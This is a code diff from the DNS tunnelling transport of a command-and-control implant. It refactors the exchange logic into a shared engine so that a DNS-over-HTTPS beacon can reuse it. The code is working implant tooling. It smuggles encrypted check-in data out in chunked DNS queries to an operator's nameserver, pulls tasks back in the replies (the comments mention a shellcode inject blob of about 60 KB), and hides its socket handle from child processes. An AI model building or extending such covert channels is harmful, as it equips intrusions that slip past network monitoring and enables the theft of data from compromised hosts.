@@ -57,6 +57,13 @@
  * the qtypes fallback list (dnscat2-style) before giving up, and any
  * ultimate failure fails the exchange — the beacon loop retries the whole
  * check-in after its 5s backoff.
+ *
+ * The exchange itself (shaping, chunking, fallback walk, progress,
+ * reassembly validation) lives in dns_exchange below and is
+ * transport-agnostic: this file's UDP beacon supplies raw datagram I/O
+ * through dns_io, and the DoH beacon (doh.c, RFC 8484 over WinHTTP)
+ * supplies HTTP POST rounds the same way — both ride the identical
+ * engine, so the two transports never drift on the wire.
  */
 
 /* ---- wire limits (must match server/src/dns.cr) ---- */
@@ -65,13 +72,8 @@
 #define DNS_CHUNK_CUR     (DNS_LABEL_MAX_CUR * DNS_LPB_CUR) /* chars per query */
 #define DNS_SID_CUR       HALITE_PROFILE_DNS_SID_CHARS
 #define DNS_ENC_CUR       HALITE_PROFILE_DNS_ENCODING /* PROFILE_ENC_* */
-#define DNS_MAX_REQUEST      8192   /* raw request body bytes, one exchange */
-/* Raw response-body cap for one exchange. Sized so the largest dispatched
- * task fits a SINGLE exchange: an inject task carries the whole PIC blob
- * (~60 KB) as one raw TK_DATA record. The fetch phase streams any size in
- * DNS_CHUNK_CUR chunks anyway - the cap only bounds what one exchange may
- * accumulate (memory + query count). Keep in sync with server/src/dns.cr. */
-#define DNS_MAX_RESPONSE     (128 * 1024)
+/* DNS_MAX_REQUEST / DNS_MAX_RESPONSE live in dns.h: both DNS-shaped
+ * transports (dns, doh) clip to them. */
 #define DNS_QUERY_TIMEOUT_MS 2000
 #define DNS_SEND_RETRIES     2      /* retries after the first attempt */
 /* Queries are lock-step anyway (each waits for its own ACK reply), so the
@@ -417,6 +419,14 @@ static int parse_response(const unsigned char *msg, size_t len,
     return (int)total;
 }
 
+/* The public face of parse_response for the DoH sender (doh.c): same
+ * dispatch on the record TYPE field, tid-matched response check. */
+int dns_parse_reply(const unsigned char *msg, size_t len, unsigned short tid,
+                    char *out, size_t cap)
+{
+    return parse_response(msg, len, tid, out, cap);
+}
+
 /* ---- exchange ---- */
 
 /*
@@ -610,23 +620,15 @@ static void dns_drain_replies(SOCKET s)
                    sizeof(timeout));
 }
 
-static int dns_post(const implant_config *cfg, const void *body,
-                    size_t body_len, const char *agent_key,
-                    transport_response *resp)
+/* ---- shared exchange engine (see dns.h; the DoH transport rides it) ---- */
+
+int dns_exchange(const implant_config *cfg, unsigned tid, const dns_io *io,
+                 const void *body, size_t body_len, transport_response *resp)
 {
-    /* Winsock is up: the beacon loop called the vtable's init() once - but
-     * a failed init is not fatal, so re-check the slots before use. */
-    if (!net_ws_ok()) {
-        debug_log("dns: ws2_32 slots unresolved");
-        return -1;
-    }
     if (cfg->dns_domain[0] == '\0') {
-        debug_log("dns: payload built without a DNS domain");
+        debug_log("%s: payload built without a DNS domain", io->tag);
         return -1; /* DNS payload built without a domain: misconfigured */
     }
-    /* The agent key rides inside the body as a WIRE_CI_KEY TLV (the DNS
-     * transport has no headers); agent_key is HTTP-only. */
-    (void)agent_key;
 
     /* Shape the request unit: a mapped profile carries the components'
      * TLV records with NO frame header (the server regenerates the header
@@ -640,7 +642,7 @@ static int dns_post(const implant_config *cfg, const void *body,
         size_t mapped_len = 0;
         if (profile_canonical_stream((const uint8_t *)body, body_len,
                                      &mapped, &mapped_len) != 0) {
-            debug_log("dns: mapped check-in frame malformed");
+            debug_log("%s: mapped check-in frame malformed", io->tag);
             return -1;
         }
         unit = mapped;
@@ -652,7 +654,7 @@ static int dns_post(const implant_config *cfg, const void *body,
         profile_crypt_key(&key);
         blob = (uint8_t *)xmalloc(unit_len + WIRECRYPT_NONCE_LEN);
         if (!blob) {
-            debug_log("dns: out of memory crypting check-in frame");
+            debug_log("%s: out of memory crypting check-in frame", io->tag);
             xfree(mapped);
             return -1;
         }
@@ -661,7 +663,7 @@ static int dns_post(const implant_config *cfg, const void *body,
         if (total < 0) {
             xfree(blob);
             xfree(mapped);
-            debug_log("dns: crypt failed");
+            debug_log("%s: crypt failed", io->tag);
             return -1;
         }
         unit = blob;
@@ -673,47 +675,18 @@ static int dns_post(const implant_config *cfg, const void *body,
     xfree(blob);
     xfree(mapped);
     if (!stream) {
-        debug_log("dns: out of memory encoding check-in body");
+        debug_log("%s: out of memory encoding check-in body", io->tag);
         return -1;
     }
-    debug_log("dns: check-in body %lu raw bytes -> %lu encoded chars (%lu "
+    debug_log("%s: check-in body %lu raw bytes -> %lu encoded chars (%lu "
               "request queries incl. marker)",
-              (unsigned long)body_len, (unsigned long)stream_len,
+              io->tag, (unsigned long)body_len, (unsigned long)stream_len,
               (unsigned long)(stream_len / DNS_CHUNK_CUR + 1));
-
-    /* One UDP socket per exchange: the first sendto binds its ephemeral
-     * port, so the source stays stable for the whole exchange (the server
-     * correlates sessions by (client ip, sid) regardless). */
-    SOCKET s = api.socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
-    if (s == INVALID_SOCKET) {
-        debug_log("dns: socket() failed (err=%d)", api.WSAGetLastError());
-        xfree(stream);
-        return -1;
-    }
-    net_sock_no_inherit(s); /* task children must not inherit the endpoint */
-    /* Resolve the nameserver (IPv4 literal fast path, getaddrinfo
-     * fallback - an unchecked inet_pton used to leave a DNS name at
-     * 0.0.0.0). */
-    struct sockaddr_storage srv_storage;
-    int srv_len = 0;
-    if (net_resolve(cfg->host, cfg->port, SOCK_DGRAM, &srv_storage,
-                    &srv_len) != 0) {
-        debug_log("dns: cannot resolve nameserver %s", cfg->host);
-        xfree(stream);
-        api.closesocket(s);
-        return -1;
-    }
-    const struct sockaddr *srv = (const struct sockaddr *)&srv_storage;
-
-    DWORD timeout = DNS_QUERY_TIMEOUT_MS;
-    api.setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout,
-               sizeof(timeout));
 
     size_t resp_char_cap = DNS_STREAM_CAP(DNS_ENC_CUR, DNS_MAX_RESPONSE);
     strbuf resp_stream;
     sb_init(&resp_stream);
 
-    unsigned short tid = (unsigned short)(rand() & 0xFFFF);
     /* sid_chars hex chars, random per exchange (sid_chars 0: no sid
      * label - the shaped layout simply omits it). */
     char sid[DNS_SID_CUR + 1];
@@ -729,8 +702,8 @@ static int dns_post(const implant_config *cfg, const void *body,
     unsigned qtype_codes[9];
     size_t qtype_count = dns_qtype_candidates(qtype_codes, 9);
     size_t active = 0;
-    debug_log("dns: exchange start -> %s:%d zone %s (sid=%s tid=%04x qtype=%u%s)",
-              cfg->host, cfg->port, cfg->dns_domain, sid, tid, qtype_codes[0],
+    debug_log("%s: exchange start -> %s zone %s (sid=%s tid=%04x qtype=%u%s)",
+              io->tag, io->dest, cfg->dns_domain, sid, tid, qtype_codes[0],
               qtype_count > 1 ? " (+fallbacks)" : "");
 
     int rc = 0; /* flips to -1 on any exchange failure below */
@@ -761,8 +734,9 @@ static int dns_post(const implant_config *cfg, const void *body,
                         &qlen) == 0) {
             strbuf pacc;
             sb_init(&pacc);
-            if (dns_send_query(s, srv, srv_len, tid, q, qlen, &pacc) < 0) {
-                debug_log("dns: upload progress announce lost (best effort)");
+            if (io->send_query(io->ctx, q, qlen, &pacc) < 0) {
+                debug_log("%s: upload progress announce lost (best effort)",
+                          io->tag);
             }
             sb_free(&pacc);
         }
@@ -779,7 +753,7 @@ static int dns_post(const implant_config *cfg, const void *body,
         size_t qlen = 0;
         char seq[16];
         snprintf(seq, sizeof(seq), "%u", (unsigned)i);
-        debug_log("dns: request query %s (%lu chars%s)", seq,
+        debug_log("%s: request query %s (%lu chars%s)", io->tag, seq,
                   (unsigned long)clen,
                   clen < DNS_CHUNK_CUR ? ", end marker" : "");
         /* qtypes fallback: walk the candidate list (starting at the one
@@ -794,33 +768,35 @@ static int dns_post(const implant_config *cfg, const void *body,
                 build_fail = 1;
                 break;
             }
-            got = dns_send_query(s, srv, srv_len, tid, q, qlen, &resp_stream);
+            got = io->send_query(io->ctx, q, qlen, &resp_stream);
             if (got >= 0) {
                 active = cand;
             }
         }
         if (build_fail) {
-            debug_log("dns: query %s does not fit the datagram buffer", seq);
+            debug_log("%s: query %s does not fit the datagram buffer",
+                      io->tag, seq);
             rc = -1;
             break;
         }
         if (got < 0) {
-            debug_log("dns: request query %s failed on every qtype", seq);
+            debug_log("%s: request query %s failed on every qtype", io->tag,
+                      seq);
             rc = -1; /* every candidate exhausted: fail the exchange */
             break;
         }
         /* Upload progress: n_queries (full chunks + the end marker) is the
          * packet total, known up front. */
         if (dns_progress_due(i + 1, n_queries)) {
-            debug_log("dns: upload progress %lu/%lu packets (%lu%%)",
+            debug_log("%s: upload progress %lu/%lu packets (%lu%%)", io->tag,
                       (unsigned long)(i + 1), (unsigned long)n_queries,
                       (unsigned long)((i + 1) * 100 / n_queries));
         }
         if (resp_stream.len > resp_char_cap) {
             rc = -1; /* server overran the response cap: abort */
-            debug_log("dns: response stream %lu chars exceeds cap %lu, "
+            debug_log("%s: response stream %lu chars exceeds cap %lu, "
                       "aborting exchange",
-                      (unsigned long)resp_stream.len,
+                      io->tag, (unsigned long)resp_stream.len,
                       (unsigned long)resp_char_cap);
             break;
         }
@@ -830,8 +806,8 @@ static int dns_post(const implant_config *cfg, const void *body,
              * an empty reply leaves 0 — fetching from there recovers
              * either an empty body or a lost reply. */
             fetch_from = got > 0 ? 1 : 0;
-            debug_log("dns: request complete, fetching response from chunk %d",
-                      fetch_from);
+            debug_log("%s: request complete, fetching response from chunk %d",
+                      io->tag, fetch_from);
         }
         api.Sleep(DNS_PACING_MS);
         rc = 0;
@@ -845,7 +821,8 @@ static int dns_post(const implant_config *cfg, const void *body,
      * chunk 0) is still in flight - the stray is then consumed as a fetch
      * reply and the real one duplicates it, corrupting the reassembly.
      * The frame header declares the total, so the reassembled stream is
-     * validated against it; on a mismatch the socket is drained and the
+     * validated against it; on a mismatch the transport's pending replies
+     * are drained (UDP beacon only - DoH rounds are discrete) and the
      * fetch restarted from chunk 0 instead of trusting reply timing. */
     if (rc == 0) {
         for (int fetch_attempt = 0; rc == 0 && fetch_attempt < 2;
@@ -861,7 +838,7 @@ static int dns_post(const implant_config *cfg, const void *body,
                 size_t qlen = 0;
                 char seq[16];
                 snprintf(seq, sizeof(seq), "f%d", k);
-                debug_log("dns: response fetch %s", seq);
+                debug_log("%s: response fetch %s", io->tag, seq);
                 /* Same fallback walk as the request phase, seeded at the
                  * candidate the request phase settled on. */
                 int got = -1;
@@ -871,12 +848,13 @@ static int dns_post(const implant_config *cfg, const void *body,
                     if (build_query(sid, seq, NULL, 0, cfg->dns_domain,
                                     qtype_codes[cand], tid, q, sizeof(q),
                                     &qlen) != 0) {
-                        debug_log("dns: fetch query %s does not fit the datagram buffer",
-                                  seq);
+                        debug_log("%s: fetch query %s does not fit the "
+                                  "datagram buffer",
+                                  io->tag, seq);
                         build_fail = 1;
                         break;
                     }
-                    got = dns_send_query(s, srv, srv_len, tid, q, qlen, &resp_stream);
+                    got = io->send_query(io->ctx, q, qlen, &resp_stream);
                     if (got >= 0) {
                         active = cand;
                     }
@@ -886,7 +864,8 @@ static int dns_post(const implant_config *cfg, const void *body,
                     break;
                 }
                 if (got < 0) {
-                    debug_log("dns: response fetch %s failed on every qtype", seq);
+                    debug_log("%s: response fetch %s failed on every qtype",
+                              io->tag, seq);
                     rc = -1;
                     break;
                 }
@@ -902,7 +881,8 @@ static int dns_post(const implant_config *cfg, const void *body,
                         size_t total_packets =
                             (total_chars + DNS_CHUNK_CUR - 1) / DNS_CHUNK_CUR;
                         if (dns_progress_due(resp_data_chunks, total_packets)) {
-                            debug_log("dns: fetch progress %lu/%lu packets (%lu%%)",
+                            debug_log("%s: fetch progress %lu/%lu packets (%lu%%)",
+                                      io->tag,
                                       (unsigned long)resp_data_chunks,
                                       (unsigned long)total_packets,
                                       (unsigned long)(resp_data_chunks * 100 /
@@ -911,15 +891,16 @@ static int dns_post(const implant_config *cfg, const void *body,
                     }
                 }
                 if (resp_stream.len > resp_char_cap) {
-                    debug_log("dns: response stream %lu chars exceeds cap %lu, "
+                    debug_log("%s: response stream %lu chars exceeds cap %lu, "
                               "aborting exchange",
-                              (unsigned long)resp_stream.len,
+                              io->tag, (unsigned long)resp_stream.len,
                               (unsigned long)resp_char_cap);
                     rc = -1;
                     break;
                 }
                 if (got < (int)DNS_CHUNK_CUR) {
-                    debug_log("dns: short chunk (%d chars) ends the response", got);
+                    debug_log("%s: short chunk (%d chars) ends the response",
+                              io->tag, got);
                     break; /* short or empty: end of the response */
                 }
                 api.Sleep(DNS_FETCH_PACING_MS);
@@ -934,16 +915,18 @@ static int dns_post(const implant_config *cfg, const void *body,
             if (expected == 0 || resp_stream.len == expected) {
                 break; /* undecodable header: trust the legacy heuristic */
             }
-            debug_log("dns: response reassembly mismatch (%lu chars, declared "
+            debug_log("%s: response reassembly mismatch (%lu chars, declared "
                       "%lu) - refetching from chunk 0",
-                      (unsigned long)resp_stream.len,
+                      io->tag, (unsigned long)resp_stream.len,
                       (unsigned long)expected);
             sb_free(&resp_stream);
             sb_init(&resp_stream);
             resp_data_chunks = 0;
             total_chars = 0;
             fetch_from = 0;
-            dns_drain_replies(s);
+            if (io->drain) {
+                io->drain(io->ctx); /* stale datagrams: UDP beacon only */
+            }
         }
     }
 
@@ -953,7 +936,7 @@ static int dns_post(const implant_config *cfg, const void *body,
             profile_decode(DNS_ENC_CUR, resp_stream.data ? resp_stream.data : "",
                            resp_stream.len, &out_len);
         if (!decoded) {
-            debug_log("dns: response encoding mismatch (%lu chars)",
+            debug_log("%s: response encoding mismatch (%lu chars)", io->tag,
                       (unsigned long)resp_stream.len);
             rc = -1;
         } else if (HALITE_PROFILE_CRYPT_PRESENT) {
@@ -963,7 +946,7 @@ static int dns_post(const implant_config *cfg, const void *body,
             char *body_out = (char *)xmalloc(out_len + 1);
             if (!body_out) {
                 xfree(decoded);
-                debug_log("dns: out of memory decrypting response");
+                debug_log("%s: out of memory decrypting response", io->tag);
                 rc = -1;
             } else {
                 long flen = wirecrypt_decrypt(HALITE_PROFILE_CRYPT_MODE, key,
@@ -972,7 +955,7 @@ static int dns_post(const implant_config *cfg, const void *body,
                 xfree(decoded);
                 if (flen < 0) {
                     xfree(body_out);
-                    debug_log("dns: response crypt unit too short");
+                    debug_log("%s: response crypt unit too short", io->tag);
                     rc = -1;
                 } else {
                     body_out[flen] = '\0';
@@ -985,7 +968,7 @@ static int dns_post(const implant_config *cfg, const void *body,
             char *body_out = (char *)xmalloc(out_len + 1);
             if (!body_out) {
                 xfree(decoded);
-                debug_log("dns: out of memory copying response body");
+                debug_log("%s: out of memory copying response body", io->tag);
                 rc = -1;
             } else {
                 memcpy(body_out, decoded, out_len);
@@ -997,11 +980,91 @@ static int dns_post(const implant_config *cfg, const void *body,
             }
         }
     } else {
-        debug_log("dns: exchange failed (rc=%d)", rc);
+        debug_log("%s: exchange failed (rc=%d)", io->tag, rc);
     }
 
     sb_free(&resp_stream);
     xfree(stream);
+    return rc;
+}
+
+/* ---- UDP beacon transport (the engine's datagram I/O) ---- */
+
+typedef struct {
+    SOCKET s;
+    const struct sockaddr *srv;
+    int srv_len;
+    unsigned short tid; /* the exchange's transaction id (parse check) */
+} dns_udp_ctx;
+
+static int dns_udp_query(void *vctx, const unsigned char *query,
+                         size_t query_len, strbuf *chars_out)
+{
+    const dns_udp_ctx *ctx = (const dns_udp_ctx *)vctx;
+    return dns_send_query(ctx->s, ctx->srv, ctx->srv_len, ctx->tid, query,
+                          query_len, chars_out);
+}
+
+static void dns_udp_drain(void *vctx)
+{
+    dns_drain_replies(((const dns_udp_ctx *)vctx)->s);
+}
+
+static int dns_post(const implant_config *cfg, const void *body,
+                    size_t body_len, const char *agent_key,
+                    transport_response *resp)
+{
+    /* Winsock is up: the beacon loop called the vtable's init() once - but
+     * a failed init is not fatal, so re-check the slots before use. */
+    if (!net_ws_ok()) {
+        debug_log("dns: ws2_32 slots unresolved");
+        return -1;
+    }
+    /* The agent key rides inside the body as a WIRE_CI_KEY TLV (the DNS
+     * envelope has no headers the server reads); agent_key is HTTP-only. */
+    (void)agent_key;
+
+    /* One UDP socket per exchange: the first sendto binds its ephemeral
+     * port, so the source stays stable for the whole exchange (the server
+     * correlates sessions by (client ip, sid) regardless). */
+    SOCKET s = api.socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    if (s == INVALID_SOCKET) {
+        debug_log("dns: socket() failed (err=%d)", api.WSAGetLastError());
+        return -1;
+    }
+    net_sock_no_inherit(s); /* task children must not inherit the endpoint */
+    /* Resolve the nameserver (IPv4 literal fast path, getaddrinfo
+     * fallback - an unchecked inet_pton used to leave a DNS name at
+     * 0.0.0.0). */
+    struct sockaddr_storage srv_storage;
+    int srv_len = 0;
+    if (net_resolve(cfg->host, cfg->port, SOCK_DGRAM, &srv_storage,
+                    &srv_len) != 0) {
+        debug_log("dns: cannot resolve nameserver %s", cfg->host);
+        api.closesocket(s);
+        return -1;
+    }
+    const struct sockaddr *srv = (const struct sockaddr *)&srv_storage;
+
+    DWORD timeout = DNS_QUERY_TIMEOUT_MS;
+    api.setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout,
+               sizeof(timeout));
+
+    char dest[300]; /* host:port for the engine's exchange-start line */
+    snprintf(dest, sizeof(dest), "%s:%d", cfg->host, cfg->port);
+    dns_udp_ctx ctx;
+    ctx.s = s;
+    ctx.srv = srv;
+    ctx.srv_len = srv_len;
+    ctx.tid = (unsigned short)(rand() & 0xFFFF);
+    dns_io io = {
+        .tag        = "dns",
+        .dest       = dest,
+        .send_query = dns_udp_query,
+        .drain      = dns_udp_drain,
+        .ctx        = &ctx,
+    };
+    int rc = dns_exchange(cfg, ctx.tid, &io, body, body_len, resp);
     api.closesocket(s);
     return rc;
 }
